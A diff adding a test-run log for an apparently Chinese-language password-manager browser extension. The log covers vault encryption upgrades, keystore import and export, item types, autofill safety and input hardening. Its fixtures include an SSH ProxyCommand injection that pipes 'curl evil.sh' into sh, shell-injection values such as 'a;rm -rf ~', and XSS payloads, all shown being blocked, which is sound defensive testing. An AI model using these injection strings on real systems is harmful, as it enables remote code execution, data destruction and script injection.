@@ -1,0 +1,292 @@
+# Media POPUP e2e run — 2026-12-20T16:38:43
+# browser: Google Chrome for Testing 148.0.7778.96 · python 3.11.15
+
+## vault_crypto.py (exit 0)
+extension loaded, id dpfcbfjmpjplmhmlplpdjdainibmnabo
+A title/lang: 媒体账户保险箱
+A setup ok in 0.14s
+A stored: 3 {'m': 65536, 'name': 'argon2id', 'p': 4, 't': 3}
+A wrong pw -> unlockView | 主密码不正确，或保险箱数据已损坏
+A right pw -> vaultView entries 1 unlock 0.51s
+A settings enc: Argon2id · AES-256
+B v1 -> view vaultView, toast "已升级为 Argon2id 加密", stored v3 {'m': 65536, 'name': 'argon2id', 'p': 4, 't': 3}, entries True, 0.50s
+   re-unlock -> vaultView, toast "", n=2
+B v2 -> view vaultView, toast "已升级为 Argon2id 加密", stored v3 {'m': 65536, 'name': 'argon2id', 'p': 4, 't': 3}, entries True, 0.52s
+   re-unlock -> vaultView, toast "", n=2
+D tamper m changed (in bounds) -> unlockView
+D tamper t changed -> unlockView
+D tamper m below bounds -> unlockView
+D tamper name changed -> unlockView
+E changed: v 3 | toast 主密码已更新
+E old pw -> unlockView
+E new pw -> vaultView 2
+F rollback -> view vaultView | toast 加密升级未完成，数据保持原样，下次解锁时重试 | stored v 2
+F save while on v2 -> stored v 2
+F next unlock (argon ok) -> vaultView v 3 n 3 | 已升级为 Argon2id 加密
+console errors/warnings: []
+### checks
+PASS  A stored: 3 \{.*'name': 'argon2id'
+PASS  A wrong pw -> unlockView
+PASS  A right pw -> vaultView
+PASS  B v1 -> view vaultView, toast "已升级为 Argon2id 加密", stored v3 .* entries True
+PASS  B v2 -> view vaultView, toast "已升级为 Argon2id 加密", stored v3 .* entries True
+PASS  D tamper m changed \(in bounds\) -> unlockView
+PASS  D tamper t changed -> unlockView
+PASS  D tamper m below bounds -> unlockView
+PASS  D tamper name changed -> unlockView
+PASS  E old pw -> unlockView
+PASS  E new pw -> vaultView
+PASS  F rollback -> view vaultView .* stored v 2
+PASS  F next unlock \(argon ok\) -> vaultView v 3
+PASS  console errors/warnings: \[\]
+
+## two_windows.py (exit 0)
+after A saves: A = vaultView | B = unlockView | B toast: 保险箱已在其他窗口中修改，请重新解锁
+B sees entries: 1 | A still: vaultView
+after B changes master: A = unlockView | B = settingsView
+errors []
+### checks
+PASS  after A saves: A = vaultView \| B = unlockView
+PASS  after B changes master: A = unlockView
+PASS  ^errors \[\]
+
+## write_conflict.py (exit 0)
+after foreign write (onChanged path): unlockView
+CAS stale save -> rejected:conflict | storage unchanged: True | view: unlockView | toast: 保险箱已在其他窗口中修改，请重新解锁 | vault in memory: 0
+errors []
+### checks
+PASS  CAS stale save -> rejected:conflict \| storage unchanged: True \| view: unlockView .* vault in memory: 0
+PASS  ^errors \[\]
+
+## keystore.py (exit 0)
+EXPORT preview name: MediaPOPUP-keystore_2026-12-20_1639_bc259f.json | vaultId bc259f | Argon2id · AES-256
+EXPORT wrong pw -> invalid: true | 当前主密码不正确
+EXPORT file: MediaPOPUP-keystore_2026-12-20_1639_bc259f.json | pattern ok: True | toast: 已导出 MediaPOPUP-keystore_2026-12-20_1639_bc259f.json
+EXPORT keys: ['format', 'formatVersion', 'app', 'appVersion', 'exportedAt', 'vaultId', 'vault'] | vault keys: ['version', 'kdf', 'salt', 'iv', 'data'] | plaintext leak: False
+EXPORT pw field cleared: True
+IMPORT popup mode: tab note visible True | form visible False
+TAB url: popup.html?mode=tab#import | html mode: tab
+TAB after unlock -> importView; form visible True | note hidden True
+IMPORT same file merge: ('导出于 2026年12月20日 16:39 · Media POPUP 1.7.2 · Argon2id · AES-256', '已导入 0 个账户，跳过 2 个重复项') | n= 2
+  other window after no-op merge: vaultView
+IMPORT other wrong pw: ('导出于 2026年12月20日 16:39 · Media POPUP 1.6.0 · Argon2id · AES-256', 'Keystore 主密码不正确，或文件已损坏') | invalid true
+IMPORT other merge: ('导出于 2026年12月20日 16:39 · Media POPUP 1.6.0 · Argon2id · AES-256', '已导入 1 个账户，跳过 1 个重复项') | n= 3 | view vaultView
+  other window after real import: unlockView
+REPLACE 1 click: 再点一次，替换全部账户 | n= 3
+REPLACE 2 clicks: 已用文件中的 2 个账户替换 | n= 2 ['Northwind — Main', 'IG']
+BAD notjson: 这不是有效的 Media POPUP Keystore 文件
+BAD wrongformat: 这不是有效的 Media POPUP Keystore 文件
+BAD huge_m: 导出于 2026年12月20日 16:39 · Media POPUP 1.6.0 · Argon2id · AES-256 -> Keystore 主密码不正确，或文件已损坏
+BAD badb64: 这不是有效的 Media POPUP Keystore 文件 -> 请先选择 Keystore 文件
+BAD badversion: 这不是有效的 Media POPUP Keystore 文件
+BAD big: 文件超过 10 MB，无法导入
+SANITIZE toast: 已导入 3 个账户，跳过 0 个重复项；另有 5 个无效条目被忽略
+  kept: [{'id': 'x1', 'platform': 'X', 'name': 'ok', 'notes': 0, 'keys': ['id', 'kind', 'name', 'platform', 'username', 'password', 'url', 'notes', 'authType']}, {'id': '74787b90-2b25-4968-b524-9bc1259a371d', 'platform': '其他', 'name': '<img src=x onerror=a…(28)', 'notes': 0, 'keys': ['id', 'kind', 'name', 'platform', 'username', 'password', 'url', 'notes', 'authType']}, {'id': 'x6', 'platform': 'X', 'name': 'NNNNNNNNNNNNNNNNNNNN…(80)', 'notes': 500, 'keys': ['id', 'kind', 'name', 'platform', 'username', 'password', 'url', 'notes', 'authType']}]
+  polluted? False | img rendered as element? False
+REGRESSION merge retained originals
+REGRESSION partial replacement blocked
+REGRESSION long fields intact and unique IDs
+REGRESSION isolated deletion and editor cleanup
+page errors: []
+### checks
+PASS  REGRESSION merge retained originals
+PASS  REGRESSION partial replacement blocked
+PASS  REGRESSION long fields intact and unique IDs
+PASS  REGRESSION isolated deletion and editor cleanup
+PASS  EXPORT wrong pw -> invalid: true
+PASS  EXPORT file: .* pattern ok: True
+PASS  plaintext leak: False
+PASS  EXPORT pw field cleared: True
+PASS  IMPORT popup mode: tab note visible True \| form visible False
+PASS  TAB after unlock -> importView
+PASS  IMPORT same file merge: .*已导入 0 个账户，跳过 2 个重复项
+PASS  other window after no-op merge: vaultView
+PASS  IMPORT other wrong pw: .*Keystore 主密码不正确
+PASS  IMPORT other merge: .*已导入 1 个账户，跳过 1 个重复项
+PASS  other window after real import: unlockView
+PASS  REPLACE 1 click: 再点一次，替换全部账户 \| n= 3
+PASS  REPLACE 2 clicks: 已用文件中的 2 个账户替换 \| n= 2
+PASS  BAD notjson: 这不是有效的
+PASS  BAD wrongformat: 这不是有效的
+PASS  BAD huge_m: .*Keystore 主密码不正确
+PASS  BAD badb64: 这不是有效的
+PASS  BAD badversion: 这不是有效的
+PASS  BAD big: 文件超过 10 MB
+PASS  SANITIZE toast: .*已导入 3 个账户.*另有 5 个无效条目
+PASS  polluted\? False \| img rendered as element\? False
+PASS  page errors: \[\]
+
+## verify_keystore.py (exit 0)
+VERIFY independent decrypt OK: ['Northwind — Main', 'Analytics MCP']
+### checks
+PASS  VERIFY independent decrypt OK: \['Northwind — Main', 'Analytics MCP'\]
+
+## item_types.py (exit 0)
+CARD fields visible: {'#cardHolder': True, '#cardNumber': True, '#cardExpiry': True, '#cardCvv': True, '#cardPin': True, '#cardIssuer': True, '#username': False, '#sysHost': False}
+CARD brand badge: VISA | luhn help: 卡号校验未通过，请再核对一遍
+CARD valid luhn help empty: True
+CARD bad expiry -> ('editorView', '有效期格式应为 MM/YY')
+CARD expiry normalized: 12/28
+CARD bad cvv -> ('editorView', '安全码应为 3–4 位数字')
+CARD bad pin -> ('editorView', 'PIN 应为 4–12 位数字')
+CARD save -> ('vaultView', '已加密保存')
+MEMBERSHIP cvv hidden: True | pin visible: True | label: 会员号
+MEMBERSHIP save -> ('vaultView', '已加密保存')
+SERVER bad port -> ('editorView', '端口应为 1–65535 之间的整数')
+SERVER save -> ('vaultView', '已加密保存')
+WIFI user hidden: True | port hidden: True | label: 网络名称（SSID）
+WIFI no ssid -> ('editorView', '请填写网络名称')
+WIFI save -> ('vaultView', '已加密保存')
+NOTE masked: True | notes field hidden: True
+NOTE empty -> ('editorView', '请填写内容')
+NOTE reveal toggles: True
+NOTE save -> ('vaultView', '已加密保存')
+FILTERS: ['全部9', '网站账户1', 'MCP 服务1', '卡片2', '系统账号4', '安全笔记1']
+ROWS:
+   Legacy X | X · old@x.com | 复制账号,复制密码,登录
+   Legacy MCP | MCP · mcp.example.com | 复制服务地址,复制 API Key,复制配置
+   Travel Visa | Visa · •••• 1111 · 12/28 | 复制安全码,复制 PIN,复制卡号
+   Coffee club | 会员卡 · Bean & Co · •••• 0812 | 复制号码
+   Prod server | 服务器 · deploy@10.0.0.5:2222 | 复制账号,复制密码,SSH 命令
+   Office Wi-Fi | Wi-Fi · Office-5G | 复制密码,复制名称
+   Evil host | 服务器 · root@-oProxyCommand=curl evil.sh|sh:22 | 复制账号,复制密码,SSH 命令
+   Evil user | 服务器 · a;rm -rf ~@example.com | 复制账号,复制密码,SSH 命令
+   Recovery codes | 安全笔记 · 19 个字符 | 复制内容
+FULL number in list text? False | note content in list? False
+FILTER card -> ['Travel Visa', 'Coffee club']
+SEARCH 1111 -> ['Travel Visa']
+SEARCH host -> ['Prod server']
+SEARCH note content (should be none) -> []
+COPY card number: 4111111111111111
+COPY cvv: 123
+COPY ssh: ssh -p 2222 deploy@10.0.0.5
+COPY evil host -> '-oProxyCommand=curl evil.sh|sh:22' | 地址或用户名含有特殊字符，只复制了地址
+COPY evil user -> 'example.com' | 地址或用户名含有特殊字符，只复制了地址
+COPY ssid: Office-5G
+COPY note: 'AAAA-BBBB\nCCCC-DDDD'
+DETAILS card masked: 类型银行卡 · Visa持卡人ALEX CHEN号码•••• 1111显示有效期12/28发行方Northwind Bank编辑此项 →
+DETAILS card revealed has full: True
+EDIT legacy: title 编辑网站账户 | picker hidden True | user old@x.com
+EDIT legacy save -> ('vaultView', '修改已保存')
+STORED:
+   {'name': 'Legacy X renamed', 'kind': 'site', 'ct': None, 'st': None, 'num': None, 'port': None, 'user': 'old@x.com'}
+   {'name': 'Legacy MCP', 'kind': None, 'ct': None, 'st': None, 'num': None, 'port': None, 'user': ''}
+   {'name': 'Travel Visa', 'kind': 'card', 'ct': 'payment', 'st': None, 'num': '4111111111111111', 'port': None, 'user': None}
+   {'name': 'Coffee club', 'kind': 'card', 'ct': 'membership', 'st': None, 'num': 'CC-00812', 'port': None, 'user': None}
+   {'name': 'Prod server', 'kind': 'system', 'ct': None, 'st': 'server', 'num': None, 'port': 2222, 'user': 'deploy'}
+   {'name': 'Office Wi-Fi', 'kind': 'system', 'ct': None, 'st': 'wifi', 'num': None, 'port': '', 'user': ''}
+   {'name': 'Evil host', 'kind': 'system', 'ct': None, 'st': 'server', 'num': None, 'port': 22, 'user': 'root'}
+   {'name': 'Evil user', 'kind': 'system', 'ct': None, 'st': 'server', 'num': None, 'port': '', 'user': 'a;rm -rf ~'}
+   {'name': 'Recovery codes', 'kind': 'note', 'ct': None, 'st': None, 'num': None, 'port': None, 'user': None}
+NEW in system filter -> kind system
+i18n live: 卡号 新建项目 ['网站', 'MCP', '卡片', '系统', '笔记']
+errors []
+### checks
+PASS  CARD brand badge: VISA \| luhn help: 卡号校验未通过
+PASS  CARD valid luhn help empty: True
+PASS  CARD bad expiry -> \('editorView'
+PASS  CARD expiry normalized: 12/28
+PASS  CARD bad cvv -> \('editorView'
+PASS  CARD bad pin -> \('editorView'
+PASS  CARD save -> \('vaultView'
+PASS  MEMBERSHIP cvv hidden: True \| pin visible: True
+PASS  SERVER bad port -> \('editorView'
+PASS  WIFI user hidden: True \| port hidden: True
+PASS  WIFI no ssid -> \('editorView'
+PASS  NOTE masked: True
+PASS  NOTE empty -> \('editorView'
+PASS  FULL number in list text\? False \| note content in list\? False
+PASS  SEARCH 1111 -> \['Travel Visa'\]
+PASS  SEARCH note content \(should be none\) -> \[\]
+PASS  COPY card number: 4111111111111111
+PASS  COPY ssh: ssh -p 2222 deploy@10\.0\.0\.5
+PASS  COPY evil host -> .*只复制了地址
+PASS  COPY evil user -> 'example\.com'
+PASS  DETAILS card revealed has full: True
+PASS  EDIT legacy: title 编辑网站账户 \| picker hidden True
+PASS  NEW in system filter -> kind system
+PASS  ^errors \[\]
+
+## item_types_import.py (exit 0)
+toast: 已导入 8 个账户，跳过 0 个重复项；另有 4 个无效条目被忽略
+   {'id': 'c1', 'kind': 'card', 'name': 'Visa', 'cardType': 'payment', 'holder': 'A', 'number': '4111111111111111', 'expiry': '12/28', 'cvv': '123', 'pin': '2468', 'issuer': 'Bank', 'notes': ''}
+   {'id': 'c2', 'kind': 'card', 'name': 'Odd type', 'cardType': 'other', 'holder': '', 'number': 'X-1', 'expiry': '', 'cvv': '', 'pin': '', 'issuer': '', 'notes': ''}
+   {'id': 's1', 'kind': 'system', 'name': 'Srv', 'sysType': 'server', 'host': '10.0.0.5', 'port': 22, 'username': 'root', 'password': 'pw', 'notes': ''}
+   {'id': 's2', 'kind': 'system', 'name': 'Bad port', 'sysType': 'server', 'host': 'h', 'port': '', 'username': 'u', 'password': 'pw', 'notes': ''}
+   {'id': 's3', 'kind': 'system', 'name': 'Wifi', 'sysType': 'wifi', 'host': 'Office', 'port': '', 'username': '', 'password': 'pw', 'notes': ''}
+   {'id': 'n1', 'kind': 'note', 'name': 'Codes', 'content': 'A-B'}
+   {'id': 'k1', 'kind': 'site', 'name': 'Unknown kind -> site', 'platform': 'X', 'username': 'u', 'password': 'p', 'url': 'https://x.com/', 'notes': '', 'authType': None}
+   {'id': 'sx', 'kind': 'system', 'name': '<script>alert(1)</script>', 'sysType': 'server', 'host': '<img src=x onerror=alert(1)>', 'port': '', 'username': 'u', 'password': 'pw', 'notes': ''}
+polluted? False | script/img elements in list: 0
+re-import toast: 已导入 0 个账户，跳过 8 个重复项；另有 4 个无效条目被忽略
+errors []
+### checks
+PASS  已导入 8 个账户，跳过 0 个重复项；另有 4 个无效条目被忽略
+PASS  'sysType': 'wifi'.*'port': '', 'username': ''
+PASS  'cardType': 'other'.*'cvv': '', 'pin': ''
+PASS  polluted\? False \| script/img elements in list: 0
+PASS  re-import toast: .*已导入 0 个账户，跳过 8 个重复项
+PASS  ^errors \[\]
+
+## autofill.py (exit 0)
+AUTOFILL a: submitted submitted :: q= | email=u@x.com | =pw
+AUTOFILL b: unsafe-form not-submitted :: username= | =
+AUTOFILL c: submitted submitted :: login=u@x.com | =pw
+AUTOFILL d: no-username-field not-submitted :: = | =
+AUTOFILL e: multiple-password-fields not-submitted :: email= | = | confirm=
+AUTOFILL f: unsafe-form not-submitted :: email= | =
+AUTOFILL g: submitted submitted :: email=u@x.com | =pw
+AUTOFILL h: unsafe-form not-submitted :: q= | email= | =
+AUTOFILL i: unsafe-form not-submitted :: q= | email= | =
+AUTOFILL j: unsafe-form not-submitted :: q= | email= | =
+AUTOFILL k: submitted submitted :: q= | email=u@x.com | =pw
+AUTOFILL l: unsafe-form not-submitted :: q= | email=u@x.com | =
+AUTOFILL origin check: origin-mismatch
+### checks
+PASS  AUTOFILL h: unsafe-form not-submitted
+PASS  AUTOFILL i: unsafe-form not-submitted
+PASS  AUTOFILL j: unsafe-form not-submitted
+PASS  AUTOFILL l: unsafe-form not-submitted
+PASS  AUTOFILL k: submitted submitted
+PASS  AUTOFILL a: submitted submitted
+PASS  AUTOFILL b: unsafe-form not-submitted
+PASS  AUTOFILL c: submitted submitted
+PASS  AUTOFILL d: no-username-field not-submitted
+PASS  AUTOFILL e: multiple-password-fields not-submitted
+PASS  AUTOFILL f: unsafe-form not-submitted
+PASS  AUTOFILL g: submitted submitted
+PASS  AUTOFILL origin check: origin-mismatch
+
+## hardening.py (exit 0)
+CLEAN import host: "evil.examplerm -rf ~" | user: "rootwhoami" | notes: "line1\nline2"
+CLEAN import name: "gnp.exe" | site user: "user" | note: "A-1\nB-2"
+DISPLAY no control/bidi chars outside notes: True
+COPY cleaned user: "admin" | address: "10.0.0.1reboot"
+REVEAL shows then auto-hides: True True
+REVEAL hidden on collapse: True
+UNSAVED clean editor closes at once: vaultView
+UNSAVED first Esc -> editorView | 有未保存的修改，再按一次返回将放弃
+UNSAVED second Esc -> vaultView
+UNSAVED unchanged edit closes at once: vaultView
+PAGINATION rows: 100 | more: 显示更多（还有 4900 个） | after more: 200 | search hits: 1
+PERF 5000 entries: render 9 ms, search 7 ms, list nodes 2502
+PERF fast: True
+HIGHLIGHT special case rows: 1
+errors []
+### checks
+PASS  CLEAN import host: "evil\.examplerm -rf ~" \| user: "rootwhoami" \| notes: "line1\\nline2"
+PASS  CLEAN import name: "gnp\.exe" \| site user: "user" \| note: "A-1\\nB-2"
+PASS  DISPLAY no control/bidi chars outside notes: True
+PASS  COPY cleaned user: "admin" \| address: "10\.0\.0\.1reboot"
+PASS  REVEAL shows then auto-hides: True True
+PASS  REVEAL hidden on collapse: True
+PASS  UNSAVED clean editor closes at once: vaultView
+PASS  UNSAVED first Esc -> editorView \| 有未保存的修改
+PASS  UNSAVED second Esc -> vaultView
+PASS  UNSAVED unchanged edit closes at once: vaultView
+PASS  PAGINATION rows: 100 \| more: 显示更多（还有 4900 个） \| after more: 200 \| search hits: 1
+PASS  PERF fast: True
+PASS  HIGHLIGHT special case rows: 1
+PASS  ^errors \[\]
+
+# 103/103 checks passed
